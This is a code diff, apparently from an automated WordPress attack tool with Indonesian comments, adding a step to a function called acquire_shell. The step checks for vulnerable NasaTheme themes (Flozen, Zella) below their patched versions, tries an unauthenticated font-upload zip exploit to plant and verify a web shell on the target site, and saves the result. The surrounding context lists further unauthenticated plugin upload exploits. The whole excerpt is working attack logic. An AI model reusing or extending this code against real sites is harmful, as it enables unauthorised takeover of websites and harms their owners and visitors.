@@ -31,6 +31,27 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
         warn('jalur wp-file-manager gagal / connector terkunci');
     }
 
+    // 1a) tema NasaTheme (Flozen < 1.5.1 / Zella < 2.6.3): wp_handle_upload + zip_packet_font -> unzip ke uploads/nasa-custom-fonts
+    if (function_exists('nasa_font_themes')) {
+        foreach (nasa_font_themes() as $slug => $tv) {
+            if (!isset($recon['themes'][$slug])) continue;
+            if (!auto_slug_allowed($slug, $opts)) { dbg('skip ' . $slug . ' (--only/--skip)'); continue; }
+            $ver = $recon['themes'][$slug]['version'] ?? null;
+            if ($ver !== null && version_compare($ver, $tv['fixed'], '>=')) {
+                warn($slug . ' v' . $ver . ' sudah ditambal (fixed ' . $tv['fixed'] . ') -> skip');
+                continue;
+            }
+            info($slug . ($ver ? ' v' . $ver : '') . ' terdeteksi -> coba ' . $tv['cve'] . ' font upload zip (unauth)...');
+            $url = try_nasa_fonts($h, $slug, $shellName, false, $ver);
+            if ($url && verify_shell($h, $url)) {
+                $shell = shell_stamp(['url' => $url, 'type' => $slug . ' font upload (' . $tv['cve'] . ')', 'user' => null]);
+                save_state($h->base, ['shell' => $shell]);
+                return $shell;
+            }
+            warn('jalur ' . $slug . ' gagal (butuh tema aktif + handler wp_handle_upload terbuka + single-site/zip diizinkan; versi < ' . $tv['fixed'] . ')');
+        }
+    }
+
     // 1b) plugin unauth lain di vuln_db (semua tanpa kredensial)
     $unauth = [
         ['slug' => 'simple-file-list', 'type' => 'simple-file-list (png -> php rename)',
